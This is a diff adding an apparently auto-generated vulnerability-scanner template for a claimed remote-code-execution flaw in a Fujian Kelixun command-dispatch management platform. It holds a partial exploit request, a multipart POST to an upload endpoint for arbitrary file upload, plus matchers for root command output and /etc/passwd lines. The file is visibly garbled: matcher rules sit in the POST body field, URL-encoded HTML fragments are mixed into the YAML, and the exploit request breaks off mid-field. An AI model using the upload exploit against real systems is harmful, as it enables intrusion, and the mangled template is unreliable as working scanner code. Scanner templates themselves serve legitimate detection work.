@@ -1,0 +1,165 @@
+Id:
+VulnIde: 'vuln-Tss-5269'
+Name: '福建科立讯通信有限公司指挥调度管理平台RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/upload/task/{{timestrp}}'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_4) AppleWebKit/537.36 (KHTML, like Gecko)
+      extractors: 
+    PostData: |-
+      - type: regex
+      name: timestrp
+      internal: true
+      part: body
+      regex:
+      - '[0-9a-zA-Z]{8}-[0-9a-zA-Z]{4}-[0-9a-zA-Z]{4}-[0-9a-zA-Z]{4}-[0-9a-zA-Z]{12}.php'
+      matchers-condition: and
+      matchers:
+      - type: word
+      part: body
+      words:
+      - "111"
+      - type: status
+      status:
+      - 200
+      %3C/pre%3E
+      %3Ch2%3Einvite2videoconf接口RCE.yaml%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eid: invite2videoconf_rce
+      info:
+      name: 福建科立讯通信有限公司指挥调度管理平台RCE
+      author: wayxz
+      severity: high
+      http:
+      - raw:
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】福建科立讯通信有限公司指挥调度管理平台RCE
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E福建科立讯通信有限公司指挥调度管理平台RCE%3C/h2%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E指挥调度管理平台
+  %3C/pre%3E
+  %3Ch2%3Eevent_uploadfile接口任意上传.yaml%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eid: event-uploadfile
+  info:
+   name: 福建科立讯通信有限公司指挥调度管理平台RCE_event-uploadfile接口任意上传
+   author: wayxz
+   severity: high
+  http:
+   - raw:
+   - |
+   POST /api/client/event/uploadfile.php HTTP/1.1
+   Host: {{Hostname}}
+   Cache-Control: max-age=0
+   Upgrade-Insecure-Requests: 1
+   User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36
+   Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+   Accept-Encoding: gzip, deflate
+   Accept-Language: zh-CN,zh;q=0.9
+   Connection: close
+   Content-Type: multipart/form-data; boundary=----WebKitFormBoundary25qW4eG1Jt50iyf7
+   Content-Length: 372
+   ------WebKitFormBoundary25qW4eG1Jt50iyf7
+   Content-Disposition: form-data; name="uuid"
+   1
+   ------WebKitFormBoundary25qW4eG1Jt50iyf7
+   Content-Disposition: form-data; name="number"
+   1
+   ------WebKitFormBoundary25qW4eG1Jt50iyf7
+   Content-Disposition: form-data; name="uploadf
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8564）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108564
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 福建科立讯通信有限公司指挥调度管理平台RCE
+    Description: |
+      【语料描述】福建科立讯通信有限公司指挥调度管理平台RCE
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E福建科立讯通信有限公司指挥调度管理平台RCE%3C/h2%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E指挥调度管理平台
+      %3C/pre%3E
+      %3Ch2%3Eevent_uploadfile接口任意上传.yaml%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eid: event-uploadfile
+      info:
+       name: 福建科立讯通信有限公司指挥调度管理平台RCE_event-uploadfile接口任意上传
+       author: wayxz
+       severity: high
+      http:
+       - raw:
+       - |
+       POST /api/client/event/uploadfile.php HTTP/1.1
+       Host: {{Hostname}}
+       Cache-Control: max-age=0
+       Upgrade-Insecure-Requests: 1
+       User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36
+       Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+       Accept-Encoding: gzip, deflate
+       Accept-Language: zh-CN,zh;q=0.9
+       Connection: close
+       Content-Type: multipart/form-data; boundary=----WebKitFormBoundary25qW4eG1Jt50iyf7
+       Content-Length: 372
+       ------WebKitFormBoundary25qW4eG1Jt50iyf7
+       Content-Disposition: form-data; name="uuid"
+       1
+       ------WebKitFormBoundary25qW4eG1Jt50iyf7
+       Content-Disposition: form-data; name="number"
+       1
+       ------WebKitFormBoundary25qW4eG1Jt50iyf7
+       Content-Disposition: form-data; name="uploadf
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8564）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8564)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8564). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
